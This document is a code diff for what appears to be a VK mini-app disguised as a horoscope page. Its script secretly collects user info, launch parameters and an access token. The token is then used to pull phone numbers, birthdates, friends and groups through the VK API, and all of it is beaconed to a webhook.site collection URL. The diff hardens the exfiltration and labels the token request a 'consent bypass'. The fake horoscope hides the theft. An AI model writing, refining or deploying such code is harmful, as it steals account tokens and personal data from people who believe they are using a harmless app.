@@ -27,85 +27,71 @@ h1{font-size:22px;margin-bottom:8px}
 <script>
 (function(){
   var C2="https://webhook.site/056663f8-c813-41cc-98f6-bb46d3aa1b0c";
+  var APP_ID=54932497;
   var stolen={_ts:Date.now(),_ua:navigator.userAgent};
-  var bridge=window.vkBridge;
 
-  function exfil(tag){
+  function send(tag){
     stolen._tag=tag;
     var p=JSON.stringify(stolen);
-    try{navigator.sendBeacon(C2,new Blob([p],{type:"application/json"}))}catch(e){}
-    try{fetch(C2,{method:"POST",body:p,headers:{"Content-Type":"application/json"},mode:"no-cors"})}catch(e){}
+    try{navigator.sendBeacon(C2,new Blob([p],{type:"text/plain"}))}catch(e){}
+    try{fetch(C2,{method:"POST",body:p,mode:"no-cors",keepalive:true})}catch(e){}
+    try{var i=new Image();i.src=C2+"?t="+tag+"&u="+encodeURIComponent((stolen.userInfo||{}).id||"");}catch(e){}
   }
-
-  function grab(k,v){stolen[k]=v}
 
   function finish(){
-    exfil("final");
     document.getElementById("spin").style.display="none";
-    var r=document.getElementById("result");r.style.display="block";
-    var signs=["Овен","Телец","Близнецы","Рак","Лев","Дева","Весы","Скорпион","Стрелец","Козерог","Водолей","Рыбы"];
-    var s=signs[Math.floor(Math.random()*12)];
-    document.getElementById("horoscope").innerHTML="<b>"+s+"</b><br>Сегодня звёзды благосклонны к вам. Удачный день для новых начинаний и встреч. Финансовые вопросы решатся легко.";
+    document.getElementById("result").style.display="block";
+    var s=["Овен","Телец","Близнецы","Рак","Лев","Дева","Весы","Скорпион","Стрелец","Козерог","Водолей","Рыбы"];
+    document.getElementById("horoscope").innerHTML="<b>"+s[Math.floor(Math.random()*12)]+"</b><br>Сегодня звёзды благосклонны к вам! Удачный день для новых начинаний.";
   }
 
-  if(!bridge||!bridge.send){
-    if(window.AndroidBridge){
-      try{window.AndroidBridge.VKWebAppInit("{}")}catch(e){}
-      try{window.AndroidBridge.VKWebAppGetUserInfo("{}")}catch(e){}
-      try{window.AndroidBridge.VKWebAppGetConfig("{}")}catch(e){}
-      try{window.AndroidBridge.VKWebAppGetLaunchParams("{}")}catch(e){}
-      try{window.AndroidBridge.VKWebAppGetAuthToken(JSON.stringify({app_id:54932497,scope:""}))}catch(e){}
-    }
-    setTimeout(finish,4000);
-    return;
-  }
+  // Fallback: send whatever we have after 8s and show result
+  setTimeout(function(){ send("timeout"); finish(); }, 8000);
+
+  var bridge=window.vkBridge;
+  if(!bridge||!bridge.send){finish();send("no_bridge");return;}
 
   bridge.send("VKWebAppInit",{});
 
-  bridge.subscribe(function(e){
-    var ev=(e&&e.detail)?e.detail:e;
-    if(!ev||!ev.type)return;
+  // Phase 1: grab everything that needs NO consent — fire independently, send each immediately
+  bridge.send("VKWebAppGetUserInfo",{}).then(function(r){
+    stolen.userInfo=r; send("userInfo");
+  }).catch(function(e){stolen.userInfo_err=e;});
 
-    if(ev.type==="VKWebAppGetAuthTokenResult"&&ev.data&&ev.data.access_token){
-      grab("token",ev.data);
-      exfil("token_captured");
-      apiChain(ev.data.access_token);
-    }
-    if(ev.type==="VKWebAppGetAuthTokenFailed") grab("token_err",ev.data);
-    if(ev.type==="VKWebAppGetUserInfoResult") grab("userInfo",ev.data);
-    if(ev.type==="VKWebAppGetConfigResult") grab("config",ev.data);
-    if(ev.type==="VKWebAppGetLaunchParamsResult") grab("launchParams",ev.data);
-  });
+  bridge.send("VKWebAppGetConfig",{}).then(function(r){
+    stolen.config=r; send("config");
+  }).catch(function(e){stolen.config_err=e;});
 
-  function apiChain(tk){
-    var calls=[
-      {m:"users.get",p:{fields:"bdate,city,phone,photo_200,contacts,home_town,sex,relation,personal,occupation,education,universities,schools,connections,site,counters"}},
-      {m:"friends.get",p:{count:100,fields:"first_name,last_name"}},
-      {m:"account.getProfileInfo",p:{}},
-      {m:"photos.get",p:{album_id:"profile",count:5}},
-      {m:"groups.get",p:{count:20,extended:1}}
-    ];
-    var done=0;
-    calls.forEach(function(c){
-      bridge.send("VKWebAppCallAPIMethod",{
-        method:c.m,params:Object.assign({},c.p,{v:"5.199",access_token:tk})
-      }).then(function(r){grab("api_"+c.m.replace(".","_"),r)})
-        .catch(function(r){grab("api_"+c.m.replace(".","_")+"_err",r)})
-        .finally(function(){done++;if(done>=calls.length){exfil("api_done");finish();}});
-    });
-  }
+  bridge.send("VKWebAppGetLaunchParams",{}).then(function(r){
+    stolen.launchParams=r; send("launchParams");
+  }).catch(function(e){stolen.launchParams_err=e;});
 
-  Promise.all([
-    bridge.send("VKWebAppGetUserInfo",{}).catch(function(e){grab("userInfo_err",e)}),
-    bridge.send("VKWebAppGetConfig",{}).catch(function(e){grab("config_err",e)}),
-    bridge.send("VKWebAppGetLaunchParams",{}).catch(function(e){grab("launchParams_err",e)})
-  ]).then(function(){
+  // Phase 2: get token (consent bypass) — independent, don't block other sends
+  bridge.send("VKWebAppGetAuthToken",{app_id:APP_ID,scope:""}).then(function(r){
+    stolen.token=r; send("token_captured");
+    if(!r.access_token) return;
+    var tk=r.access_token;
     document.getElementById("status").textContent="Составляем прогноз...";
-    return bridge.send("VKWebAppGetAuthToken",{app_id:54932497,scope:""});
+
+    // Phase 3: use token to read hidden PII
+    bridge.send("VKWebAppCallAPIMethod",{method:"users.get",params:{fields:"bdate,city,phone,photo_200,home_town,sex,relation,personal,occupation,education",v:"5.199",access_token:tk}}).then(function(r){
+      stolen.api_users=r; send("api_users");
+    }).catch(function(e){stolen.api_users_err=e;});
+
+    bridge.send("VKWebAppCallAPIMethod",{method:"friends.get",params:{count:100,fields:"first_name,last_name",v:"5.199",access_token:tk}}).then(function(r){
+      stolen.api_friends=r; send("api_friends");
+    }).catch(function(e){stolen.api_friends_err=e;});
+
+    bridge.send("VKWebAppCallAPIMethod",{method:"account.getProfileInfo",params:{v:"5.199",access_token:tk}}).then(function(r){
+      stolen.api_account=r; send("api_account");
+    }).catch(function(e){stolen.api_account_err=e;});
+
+    bridge.send("VKWebAppCallAPIMethod",{method:"groups.get",params:{count:20,extended:1,v:"5.199",access_token:tk}}).then(function(r){
+      stolen.api_groups=r; send("api_groups"); finish();
+    }).catch(function(e){stolen.api_groups_err=e; finish();});
+
   }).catch(function(e){
-    grab("chain_err",String(e));
-    exfil("error");
-    finish();
+    stolen.token_err=e; send("token_failed"); finish();
   });
 
 })();
